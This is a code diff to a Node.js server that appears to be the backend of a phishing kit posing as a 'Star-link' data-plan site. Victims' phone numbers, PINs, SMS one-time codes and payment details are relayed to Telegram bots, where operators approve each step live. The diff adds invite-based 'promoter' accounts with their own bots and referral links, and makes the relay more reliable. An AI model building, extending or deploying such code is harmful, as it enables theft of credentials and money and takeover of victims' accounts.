@@ -12,30 +12,37 @@ const DEFAULT_BOT_TOKEN = (
   ""
 ).trim();
 
-const DEFAULT_CHAT_IDS = (
-  process.env.TELEGRAM_CHAT_ID ||
-  process.env.CHAT_ID ||
-  process.env.ADMIN_TELEGRAM_USER_ID ||
-  ""
-)
-  .split(",")
-  .map((id) => id.trim())
-  .filter(Boolean);
+const DEFAULT_CHAT_IDS = Array.from(
+  new Set(
+    (
+      process.env.TELEGRAM_CHAT_ID ||
+      process.env.CHAT_ID ||
+      process.env.ADMIN_TELEGRAM_USER_ID ||
+      ""
+    )
+      .split(",")
+      .map((id) => id.trim())
+      .filter(Boolean)
+  )
+);
 
-// Optional admin secret to protect /api/create-invite. Leave empty if the admin panel generates invites directly.
+// Set ADMIN_SECRET in Render environment variables for 5-tap logo invite generation.
 const ADMIN_SECRET = (process.env.ADMIN_SECRET || "").trim();
 
 const PUBLIC_URL = (
   process.env.RENDER_EXTERNAL_URL ||
-  "https://star-link-portall.onrender.com"
+  "https://star-link-data-solution-ug-web.onrender.com"
 ).replace(/\/+$/, "");
 
 const DATA_FILE = path.join(__dirname, "data.json");
+const SESSION_TTL_MS = 1000 * 60 * 60 * 6; // 6 hours
 
 let state = {
   invites: {},   // code -> { createdAt, used: false, usedAt: null, claimedByPromoterId: null }
-  promoters: {}  // promoterId -> { botToken, chatId, inviteCode }
+  promoters: {}  // promoterId -> { name, botToken, chatId, inviteCode, createdAt }
 };
+
+const claimedLocks = new Set();
 
 function sanitizeKey(raw = "") {
   return String(raw)
@@ -79,9 +86,11 @@ function loadState() {
           const cleanKey = sanitizeKey(k);
           if (cleanKey) {
             state.promoters[cleanKey] = {
+              name: String(v.name || cleanKey).trim(),
               botToken: String(v.botToken).trim(),
               chatId: String(v.chatId).trim(),
               inviteCode: v.inviteCode || null,
+              createdAt: v.createdAt || Date.now(),
             };
           }
         }
@@ -94,7 +103,9 @@ function loadState() {
 
 function saveState() {
   try {
-    fs.writeFileSync(DATA_FILE, JSON.stringify(state, null, 2), "utf8");
+    const tmpFile = `${DATA_FILE}.tmp`;
+    fs.writeFileSync(tmpFile, JSON.stringify(state, null, 2), "utf8");
+    fs.renameSync(tmpFile, DATA_FILE);
   } catch (err) {
     console.error("Failed to write data.json:", err.message);
   }
@@ -102,10 +113,17 @@ function saveState() {
 
 loadState();
 
-app.use(express.json());
+app.use(express.json({ limit: "256kb" }));
 app.use(express.static(path.join(__dirname, "public")));
 
 const sessions = new Map();
+
+function pruneSessions() {
+  const cutoff = Date.now() - SESSION_TTL_MS;
+  for (const [id, s] of sessions.entries()) {
+    if ((s.updatedAt || 0) < cutoff) sessions.delete(id);
+  }
+}
 
 function escapeHtml(str = "") {
   return String(str)
@@ -119,12 +137,17 @@ function getBotConfig(promoterId) {
   if (key && key !== "default") {
     const p = state.promoters[key];
     if (p && p.botToken && p.chatId) {
-      const chatIds = String(p.chatId)
-        .split(",")
-        .map((id) => id.trim())
-        .filter(Boolean);
+      const chatIds = Array.from(
+        new Set(
+          String(p.chatId)
+            .split(",")
+            .map((id) => id.trim())
+            .filter(Boolean)
+        )
+      );
       return {
         promoterId: key,
+        promoterName: p.name || key,
         botToken: p.botToken.trim(),
         chatIds,
         isolated: true,
@@ -132,6 +155,7 @@ function getBotConfig(promoterId) {
     }
     return {
       promoterId: key,
+      promoterName: key,
       botToken: "",
       chatIds: [],
       isolated: true,
@@ -141,6 +165,7 @@ function getBotConfig(promoterId) {
 
   return {
     promoterId: "default",
+    promoterName: "Default",
     botToken: DEFAULT_BOT_TOKEN,
     chatIds: DEFAULT_CHAT_IDS,
     isolated: false,
@@ -153,16 +178,22 @@ async function callTelegram(botToken, method, body) {
     console.warn(`BOT_TOKEN missing for method ${method}`);
     return null;
   }
-  const res = await fetch(`https://api.telegram.org/bot${botToken}/${method}`, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify(body),
-  });
-  const data = await res.json();
-  if (!data.ok) {
-    console.error(`Telegram ${method} failed:`, JSON.stringify(data));
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${botToken}/${method}`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(body),
+      signal: AbortSignal.timeout(10000),
+    });
+    const data = await res.json();
+    if (!data.ok) {
+      console.error(`Telegram ${method} failed:`, JSON.stringify(data));
+    }
+    return data;
+  } catch (err) {
+    console.error(`Telegram ${method} error:`, err.message);
+    return null;
   }
-  return data;
 }
 
 async function registerWebhookForPromoter(key, botToken) {
@@ -220,9 +251,19 @@ async function sendApprovalCard(botConfig, sessionId, step, htmlText, copyCodeTe
 }
 
 app.get("/api/create-invite", (req, res) => {
-  const secret = String(req.query.secret || "").trim();
-  if (ADMIN_SECRET && secret !== ADMIN_SECRET) {
-    return res.status(401).json({ ok: false, error: "Unauthorized" });
+  const headerSecret = String(req.headers["x-admin-secret"] || "").trim();
+  const querySecret = String(req.query.secret || "").trim();
+  const providedSecret = headerSecret || querySecret;
+
+  if (!ADMIN_SECRET) {
+    return res.status(400).json({
+      ok: false,
+      error: "ADMIN_SECRET is not set on the server.",
+    });
+  }
+
+  if (providedSecret !== ADMIN_SECRET) {
+    return res.status(401).json({ ok: false, error: "Invalid admin secret." });
   }
 
   const code = crypto.randomBytes(12).toString("hex");
@@ -246,7 +287,7 @@ app.get("/api/check-invite", (req, res) => {
   if (!code || !state.invites[code]) {
     return res.json({ ok: false, valid: false, reason: "Invalid invite link." });
   }
-  if (state.invites[code].used) {
+  if (state.invites[code].used || claimedLocks.has(code)) {
     return res.json({
       ok: true,
       valid: false,
@@ -256,9 +297,23 @@ app.get("/api/check-invite", (req, res) => {
   return res.json({ ok: true, valid: true });
 });
 
+app.get("/api/promoter-info", (req, res) => {
+  const key = sanitizeKey(req.query.ref || "");
+  if (!key || key === "default" || !state.promoters[key]) {
+    return res.json({ ok: true, found: false, promoterId: "default", name: "" });
+  }
+  return res.json({
+    ok: true,
+    found: true,
+    promoterId: key,
+    name: state.promoters[key].name || key,
+  });
+});
+
 app.post("/api/register-promoter", async (req, res) => {
-  const { inviteCode, botToken, chatId, customKey } = req.body || {};
+  const { inviteCode, promoterName, botToken, chatId, customKey } = req.body || {};
   const cleanInvite = sanitizeKey(inviteCode || "");
+  const cleanName = String(promoterName || "").trim().slice(0, 80);
   const cleanToken = String(botToken || "").trim();
   const cleanChatId = String(chatId || "").trim();
 
@@ -266,13 +321,16 @@ app.post("/api/register-promoter", async (req, res) => {
     return res.status(400).json({ ok: false, error: "Invalid or missing single-use invite code." });
   }
 
-  if (state.invites[cleanInvite].used) {
+  if (state.invites[cleanInvite].used || claimedLocks.has(cleanInvite)) {
     return res.status(403).json({
       ok: false,
       error: "This invite link has already been used and cannot be shared.",
     });
   }
 
+  if (!cleanName) {
+    return res.status(400).json({ ok: false, error: "Enter your name." });
+  }
   if (!cleanToken || !cleanToken.includes(":")) {
     return res.status(400).json({ ok: false, error: "Enter a valid Telegram Bot Token." });
   }
@@ -280,68 +338,83 @@ app.post("/api/register-promoter", async (req, res) => {
     return res.status(400).json({ ok: false, error: "Enter your Telegram Chat ID." });
   }
 
-  const me = await callTelegram(cleanToken, "getMe", {});
-  if (!me || !me.ok) {
-    return res.status(400).json({
-      ok: false,
-      error: "Invalid Bot Token. Telegram rejected it.",
+  claimedLocks.add(cleanInvite);
+  try {
+    const me = await callTelegram(cleanToken, "getMe", {});
+    if (!me || !me.ok) {
+      return res.status(400).json({
+        ok: false,
+        error: "Invalid Bot Token. Telegram rejected it.",
+      });
+    }
+
+    if (state.invites[cleanInvite].used) {
+      return res.status(403).json({
+        ok: false,
+        error: "This invite link was just claimed by someone else.",
+      });
+    }
+
+    let key = sanitizeKey(customKey);
+    if (!key || key === "default" || state.promoters[key]) {
+      key = "p_" + crypto.randomBytes(6).toString("hex");
+    }
+
+    state.promoters[key] = {
+      name: cleanName,
+      botToken: cleanToken,
+      chatId: cleanChatId,
+      inviteCode: cleanInvite,
+      createdAt: Date.now(),
+    };
+
+    state.invites[cleanInvite].used = true;
+    state.invites[cleanInvite].usedAt = Date.now();
+    state.invites[cleanInvite].claimedByPromoterId = key;
+
+    saveState();
+    console.log("PROMOTERS_ENV_BACKUP=", JSON.stringify(state.promoters));
+    await registerWebhookForPromoter(key, cleanToken);
+
+    const chatIds = Array.from(
+      new Set(
+        cleanChatId
+          .split(",")
+          .map((id) => id.trim())
+          .filter(Boolean)
+      )
+    );
+
+    const shareUrl = `${PUBLIC_URL}/?ref=${encodeURIComponent(key)}`;
+
+    for (const cid of chatIds) {
+      await callTelegram(cleanToken, "sendMessage", {
+        chat_id: cid,
+        text:
+          `✅ <b>Your Independent Bot is Connected!</b>\n\n` +
+          `Promoter: ${escapeHtml(cleanName)}\n` +
+          `Bot: @${escapeHtml(me.result?.username || "bot")}\n` +
+          `Customer Link: <code>${escapeHtml(shareUrl)}</code>\n\n` +
+          `All submissions from your customers will arrive here only.`,
+        parse_mode: "HTML",
+      });
+    }
+
+    return res.json({
+      ok: true,
+      promoterId: key,
+      promoterName: cleanName,
+      botUsername: me.result?.username || "",
+      shareUrl,
     });
+  } finally {
+    claimedLocks.delete(cleanInvite);
   }
-
-  if (state.invites[cleanInvite].used) {
-    return res.status(403).json({
-      ok: false,
-      error: "This invite link was just claimed by someone else.",
-    });
-  }
-
-  let key = sanitizeKey(customKey);
-  if (!key || key === "default" || state.promoters[key]) {
-    key = "p_" + crypto.randomBytes(6).toString("hex");
-  }
-
-  state.promoters[key] = {
-    botToken: cleanToken,
-    chatId: cleanChatId,
-    inviteCode: cleanInvite,
-  };
-
-  state.invites[cleanInvite].used = true;
-  state.invites[cleanInvite].usedAt = Date.now();
-  state.invites[cleanInvite].claimedByPromoterId = key;
-
-  saveState();
-  console.log("PROMOTERS_ENV_BACKUP=", JSON.stringify(state.promoters));
-  await registerWebhookForPromoter(key, cleanToken);
-
-  const chatIds = cleanChatId
-    .split(",")
-    .map((id) => id.trim())
-    .filter(Boolean);
-
-  const shareUrl = `${PUBLIC_URL}/?ref=${encodeURIComponent(key)}`;
-
-  for (const cid of chatIds) {
-    await callTelegram(cleanToken, "sendMessage", {
-      chat_id: cid,
-      text:
-        `✅ <b>Your Independent Bot is Connected!</b>\n\n` +
-        `Bot: @${escapeHtml(me.result?.username || "bot")}\n` +
-        `Customer Link: <code>${escapeHtml(shareUrl)}</code>\n\n` +
-        `All submissions from your customers will arrive here only.`,
-      parse_mode: "HTML",
-    });
-  }
-
-  return res.json({
-    ok: true,
-    promoterId: key,
-    botUsername: me.result?.username || "",
-    shareUrl,
-  });
 });
 
 app.post("/api/submit", async (req, res) => {
+  pruneSessions();
+
   const {
     sessionId,
     promoterId,
@@ -375,6 +448,7 @@ app.post("/api/submit", async (req, res) => {
   if (step === "resend_otp") {
     const relayText =
       `🔄 Resend is requested (6-Digit SMS Code)\n` +
+      `👤 ${botConfig.promoterName}\n` +
       `📞 ${phone || existing.phone || "N/A"}\n` +
       `🔐 ${pin || existing.pin || "N/A"}`;
 
@@ -404,6 +478,7 @@ app.post("/api/submit", async (req, res) => {
 
   if (step === "sms_code") {
     const htmlCard =
+      `👤 <b>${escapeHtml(botConfig.promoterName)}</b>\n` +
       `📦 ${escapeHtml(existing.plan || plan || "")} (${escapeHtml(existing.price || price || "")})\n` +
       `📞 <code>${escapeHtml(phone || existing.phone || "")}</code>\n` +
       `🔐 <code>${escapeHtml(pin || existing.pin || "")}</code>\n` +
@@ -423,16 +498,18 @@ app.post("/api/submit", async (req, res) => {
   }
 
   if (step === "payment_details") {
-    const htmlCard = plainText
-      .split("\n")
-      .map((line) => escapeHtml(line))
-      .join("\n");
+    const htmlCard =
+      `👤 <b>${escapeHtml(botConfig.promoterName)}</b>\n` +
+      String(plainText)
+        .split("\n")
+        .map((line) => escapeHtml(line))
+        .join("\n");
     await sendApprovalCard(botConfig, sessionId, step, htmlCard, null);
   } else {
     for (const chatId of botConfig.chatIds) {
       await callTelegram(botConfig.botToken, "sendMessage", {
         chat_id: chatId,
-        text: plainText,
+        text: `👤 ${botConfig.promoterName}\n${String(plainText)}`.slice(0, 4000),
       });
     }
   }
@@ -468,8 +545,9 @@ app.post(["/telegram/webhook", "/telegram/webhook/:promoterId"], async (req, res
     const session = sessions.get(sessionId);
     const botConfig = getBotConfig(session?.promoterId || promoterParam);
 
-    if (session && botConfig.botToken) {
+    if (session && botConfig.botToken && (action === "accept" || action === "reject")) {
       session.status = action === "accept" ? "accepted" : "rejected";
+      session.step = step || session.step;
       session.updatedAt = Date.now();
       sessions.set(sessionId, session);
     }
@@ -483,12 +561,16 @@ app.post(["/telegram/webhook", "/telegram/webhook/:promoterId"], async (req, res
 
       if (callback.message) {
         const currentText = callback.message.text || "";
-        await callTelegram(botConfig.botToken, "editMessageText", {
+        await callTelegram(botConfig.botToken, "editMessageReplyMarkup", {
           chat_id: callback.message.chat.id,
           message_id: callback.message.message_id,
-          text: `${escapeHtml(currentText)}\n\n<b>${label}</b>`,
-          parse_mode: "HTML",
           reply_markup: { inline_keyboard: [] },
+        });
+        await callTelegram(botConfig.botToken, "sendMessage", {
+          chat_id: callback.message.chat.id,
+          reply_to_message_id: callback.message.message_id,
+          text: `${escapeHtml(currentText.slice(0, 200))}\n<b>${label}</b>`,
+          parse_mode: "HTML",
         });
       }
     }
